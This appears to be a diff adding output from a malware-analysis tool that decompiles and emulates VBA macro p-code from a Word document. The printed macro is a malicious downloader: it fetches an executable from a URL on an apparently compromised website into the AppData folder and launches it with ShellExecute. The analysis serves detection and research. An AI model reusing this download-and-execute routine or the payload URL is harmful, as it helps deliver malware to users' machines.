@@ -1,0 +1,23 @@
+PCODE:project                                    , Decode          , project=1 source=word/vbaProject.bin
+PCODE:ThisDocument                              , Decode          , compiled_size=2607, body_size=398, lines=45, instructions=43
+PCODE:ThisDocument:6                            , Decompiled      , ChangeNumbers()
+PCODE:ThisDocument:15                           , Declaration     , Text As String
+PCODE:ThisDocument:15                           , Declaration     , text1 As String
+PCODE:ThisDocument:15                           , Declaration     , text2 As String
+PCODE:ThisDocument:16                           , Decompiled      , text1 = "filetest.EXE"
+PCODE:ThisDocument:17                           , Decompiled      , text2 = (Environ("AppData") & text1)
+PCODE:ThisDocument:19                           , Decompiled      , Text = "http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php"
+PCODE:ThisDocument:21                           , Decompiled      , ChangeText(Text, text2)
+PCODE:ThisDocument:24                           , Decompiled      , End
+PCODE:ThisDocument:25                           , Decompiled      , Exit Sub
+PCODE:ThisDocument:30                           , Decompiled      , URLDownloadToFile(0, a, B, 0, 0)
+PCODE:ThisDocument:31                           , Decompiled      , ShellExecute(0, "open", B, "", vbNullString, vbNormalFocus)
+PCODE:ThisDocument:33                           , Decompiled      , End
+PCODE:ThisDocument:41                           , Decompiled      , Exit Sub
+PCODE:ThisDocument:6                             , CallEvaluation    , ChangeNumbers()
+PCODE:ThisDocument:17                            , EnvEmulation      , Environ("AppData") -> "C:\\Users\\Public\\AppData\\Roaming"
+PCODE:ThisDocument:21                            , StringValue       , Text -> "http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php"
+PCODE:ThisDocument:21                            , StringValue       , text2 -> "C:\\Users\\Public\\AppData\\Roamingfiletest.EXE"
+PCODE:ThisDocument:21                            , CallEvaluation    , ChangeText("http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php", "C:\\Users\\Public\\AppData\\Roamingfiletest.EXE")
+PCODE:ThisDocument:30                            , HostAction        , urlmon!URLDownloadToFileA(0, a, B, 0, 0)
+PCODE:ThisDocument:31                            , HostAction        , shell32.dll!ShellExecuteA(0, "open", B, "", vbNullString, vbNormalFocus)
